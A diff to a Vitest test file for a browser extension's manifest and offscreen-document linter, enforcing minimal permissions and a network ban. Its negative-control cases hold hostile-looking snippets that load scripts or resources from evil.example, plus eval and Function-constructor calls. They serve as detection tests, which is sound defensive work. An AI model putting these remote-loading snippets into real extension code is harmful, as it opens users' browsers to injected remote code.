@@ -1,14 +1,19 @@
 import { describe, expect, it } from "vitest";
-import { lintManifest } from "./manifest-lint.ts";
+import { lintManifest, lintOffscreen, lintOffscreenDocument } from "./manifest-lint.ts";
 import { BUDGET_GZ_BYTES, evaluateSize } from "./size-gate.ts";
 
 const GOOD_BUNDLE =
   'const o={noScriptStartedPostMessage:!0};this.options?.noScriptStartedPostMessage||window.postMessage("x","*");';
 const good = {
   manifest_version: 3,
-  permissions: [],
+  permissions: ["offscreen"],
+  host_permissions: ["https://codeload.github.com/*"],
   content_scripts: [{ matches: ["https://github.com/*"], js: ["content-scripts/content.js"] }],
 };
+const cs = (extra: Record<string, unknown>) => ({
+  ...good,
+  content_scripts: [{ ...good.content_scripts[0], ...extra }],
+});
 const read = (src: string) => () => src;
 const lint = (m: unknown, src = GOOD_BUNDLE) => lintManifest(m, read(src));
 
@@ -17,10 +22,51 @@ describe("lintManifest", () => {
     expect(lint(good)).toEqual([]);
   });
   it.each([
-    ["permissions", { ...good, permissions: ["tabs"] }, "permissions must be empty"],
-    ["host_permissions", { ...good, host_permissions: ["https://*/*"] }, "host_permissions"],
+    ["permissions (extra tabs)", { ...good, permissions: ["offscreen", "tabs"] }, "permissions must be exactly"],
+    [
+      "permissions (extra scripting)",
+      { ...good, permissions: ["offscreen", "scripting"] },
+      "permissions must be exactly",
+    ],
+    ["permissions (extra storage)", { ...good, permissions: ["offscreen", "storage"] }, "permissions must be exactly"],
+    ["permissions (offscreen missing)", { ...good, permissions: [] }, "permissions must be exactly"],
+    ["permissions (absent)", { ...good, permissions: undefined }, "permissions must be exactly"],
+    ["permissions (not an array)", { ...good, permissions: "offscreen" }, "permissions must be exactly"],
+    ["host_permissions (wildcard)", { ...good, host_permissions: ["https://*/*"] }, "host_permissions must be exactly"],
+    [
+      "host_permissions (<all_urls>)",
+      { ...good, host_permissions: ["<all_urls>"] },
+      "host_permissions must be exactly",
+    ],
+    [
+      "host_permissions (http)",
+      { ...good, host_permissions: ["http://codeload.github.com/*"] },
+      "host_permissions must be exactly",
+    ],
+    [
+      "host_permissions (api.github.com)",
+      { ...good, host_permissions: ["https://codeload.github.com/*", "https://api.github.com/*"] },
+      "host_permissions must be exactly",
+    ],
+    [
+      "host_permissions (other github subdomain)",
+      { ...good, host_permissions: ["https://raw.github.com/*"] },
+      "host_permissions must be exactly",
+    ],
+    [
+      "host_permissions (github wildcard subdomain)",
+      { ...good, host_permissions: ["https://*.github.com/*"] },
+      "host_permissions must be exactly",
+    ],
+    ["host_permissions (empty)", { ...good, host_permissions: [] }, "host_permissions must be exactly"],
+    ["host_permissions (absent)", { ...good, host_permissions: undefined }, "host_permissions must be exactly"],
     ["optional_host_permissions", { ...good, optional_host_permissions: ["https://*/*"] }, "optional_host_permissions"],
     ["web_accessible_resources", { ...good, web_accessible_resources: [] }, "web_accessible_resources"],
+    [
+      "web_accessible_resources (non-empty)",
+      { ...good, web_accessible_resources: [{ resources: ["offscreen.html"], matches: ["https://github.com/*"] }] },
+      "web_accessible_resources",
+    ],
     ["externally_connectable", { ...good, externally_connectable: { matches: [] } }, "externally_connectable"],
     ["manifest_version", { ...good, manifest_version: 2 }, "manifest_version must be 3"],
     [
@@ -37,10 +83,44 @@ describe("lintManifest", () => {
   ])("rejects a bad %s", (_name, m, fragment) => {
     expect(lint(m).join("\n")).toContain(fragment);
   });
-  it("allows empty host_permissions and an absent permissions key", () => {
-    expect(lint({ ...good, host_permissions: [] })).toEqual([]);
-    const { permissions: _omit, ...noPerms } = good;
-    expect(lint(noPerms)).toEqual([]);
+  it.each([
+    ["optional_permissions (non-empty)", { ...good, optional_permissions: ["tabs"] }, "optional_permissions"],
+    ["optional_permissions (empty)", { ...good, optional_permissions: [] }, "optional_permissions"],
+    [
+      "content_security_policy",
+      { ...good, content_security_policy: { extension_pages: "script-src *" } },
+      "content_security_policy",
+    ],
+    [
+      "declarative_net_request",
+      { ...good, declarative_net_request: { rule_resources: [] } },
+      'key "declarative_net_request"',
+    ],
+    ["sandbox", { ...good, sandbox: { pages: ["a.html"] } }, 'key "sandbox"'],
+    ["side_panel", { ...good, side_panel: { default_path: "a.html" } }, 'key "side_panel"'],
+    ["commands", { ...good, commands: {} }, 'key "commands"'],
+    ["action", { ...good, action: {} }, 'key "action"'],
+    ["chrome_url_overrides", { ...good, chrome_url_overrides: { newtab: "a.html" } }, 'key "chrome_url_overrides"'],
+    ["content_scripts world", cs({ world: "MAIN" }), "content_scripts[0].world"],
+    ["content_scripts all_frames", cs({ all_frames: true }), "content_scripts[0].all_frames"],
+    [
+      "content_scripts exclude_matches",
+      cs({ exclude_matches: ["https://github.com/a"] }),
+      "content_scripts[0].exclude_matches",
+    ],
+    ["content_scripts match_origin_as_fallback", cs({ match_origin_as_fallback: true }), "match_origin_as_fallback"],
+    ["content_scripts run_at document_start", cs({ run_at: "document_start" }), "run_at must be document_idle"],
+  ])("rejects an unlisted manifest surface: %s", (_name, m, fragment) => {
+    expect(lint(m).join("\n")).toContain(fragment);
+  });
+  it("accepts run_at document_idle and a version/name/description/background manifest", () => {
+    expect(lint(cs({ run_at: "document_idle" }))).toEqual([]);
+    expect(lint({ ...good, name: "n", description: "d", version: "1.0.0" })).toEqual([]);
+  });
+  it("accepts exactly the founder-approved permissions (offscreen, codeload.github.com) and nothing else", () => {
+    expect(lint(good)).toEqual([]);
+    expect(good.permissions).toEqual(["offscreen"]);
+    expect(good.host_permissions).toEqual(["https://codeload.github.com/*"]);
   });
   it.each([
     ["XMLHttpRequest", "new XMLHttpRequest()"],
@@ -133,5 +213,81 @@ describe("evaluateSize", () => {
   it("sums css as well as js", () => {
     const m = { content_scripts: [{ matches: [], js: ["a.js"], css: ["a.css"] }] };
     expect(evaluateSize(m, () => 100).totalGz).toBe(200);
+  });
+});
+
+describe("lintOffscreen (network ban)", () => {
+  const html = '<!doctype html><script type="module" src="/chunks/offscreen-abc.js"></script>';
+  const lintDoc = (js: string, doc = html) => lintOffscreenDocument(doc, () => js);
+  it("accepts an inert document and bundle", () => {
+    expect(lintDoc("var a=1;")).toEqual([]);
+    expect(lintOffscreen("export{};")).toEqual([]);
+  });
+  it.each([
+    ["fetch", "fetch('https://codeload.github.com/x')"],
+    ["globalThis.fetch", "globalThis.fetch(u)"],
+    ["XMLHttpRequest", "new XMLHttpRequest()"],
+    ["WebSocket", "new WebSocket('wss://x')"],
+    ["EventSource", "new EventSource('/e')"],
+    ["sendBeacon", "navigator.sendBeacon('x')"],
+    ["importScripts remote", "importScripts('https://evil.example/a.js')"],
+    ["importScripts protocol-relative", "importScripts('//evil.example/a.js')"],
+    ["importScripts non-literal", "importScripts(u)"],
+    ["import() remote", "import('https://evil.example/a.js')"],
+    ["eval", "eval('1')"],
+  ])("rejects %s in the offscreen bundle (negative control)", (_n, snippet) => {
+    expect(lintDoc(`var a=1;${snippet}`).length).toBeGreaterThan(0);
+  });
+  it("allows importScripts of a local literal file", () => {
+    expect(lintOffscreen("importScripts('analyzer-worker.js')")).toEqual([]);
+  });
+  it("rejects node: and typescript-free residue rules like other bundles", () => {
+    expect(lintDoc('import x from "node:fs"').join()).toContain("node: module");
+  });
+  it.each([
+    ["Worker", "new Worker('w.js')"],
+    ["SharedWorker", "new SharedWorker('w.js')"],
+    ["WebAssembly", "WebAssembly.instantiate(b)"],
+    ["non-literal import()", "import(u)"],
+    ["Function constructor", "Function('return 1')()"],
+    ["aliased eval", "const e=eval;e('1')"],
+  ])("rejects %s in the offscreen bundle (negative control)", (_n, snippet) => {
+    expect(lintOffscreen(`var a=1;${snippet}`).length).toBeGreaterThan(0);
+  });
+  it("accepts import.meta and a literal local import()", () => {
+    expect(lintOffscreen("var u=import.meta.url;import('./a.js')")).toEqual([]);
+  });
+  it.each([
+    ["link", '<link rel="stylesheet" href="https://evil.example/a.css">'],
+    ["img", '<img src="https://evil.example/a.png">'],
+    ["iframe", '<iframe src="https://evil.example"></iframe>'],
+    ["form", '<form action="https://evil.example"></form>'],
+    ["base", '<base href="https://evil.example/">'],
+    ["object", '<object data="https://evil.example"></object>'],
+    ["embed", '<embed src="https://evil.example">'],
+    ["svg use", '<svg><use href="https://evil.example/a.svg#x"></use></svg>'],
+    ["meta refresh", '<meta http-equiv="refresh" content="0;url=https://evil.example">'],
+  ])("rejects <%s> in the offscreen document", (_n, tag) => {
+    expect(
+      lintDoc("var a=1;", `<html><head>${tag}</head><body><script type="module" src="/a.js"></script></body></html>`)
+        .length,
+    ).toBeGreaterThan(0);
+  });
+  it("accepts the minimal built document and rejects two scripts", () => {
+    const ok =
+      '<!doctype html><html lang="en"><head><meta charset="utf-8" /><title>t</title></head><body><script type="module" crossorigin src="/chunks/o.js"></script></body></html>';
+    expect(lintDoc("var a=1;", ok)).toEqual([]);
+    expect(lintDoc("var a=1;", ok.replace("</body>", '<script src="/b.js"></script></body>')).join()).toContain(
+      "exactly one script",
+    );
+  });
+  it("rejects an inline script, a remote script, a missing script and an unreadable one", () => {
+    expect(lintDoc("", "<script>1</script>").join()).toContain("inline script");
+    expect(lintDoc("", '<script src="https://evil.example/a.js"></script>').join()).toContain("remote script");
+    expect(lintDoc("", "<html></html>").join()).toContain("exactly one script");
+    const unreadable = lintOffscreenDocument(html, () => {
+      throw new Error("ENOENT");
+    });
+    expect(unreadable.join()).toContain("cannot read offscreen script");
   });
 });
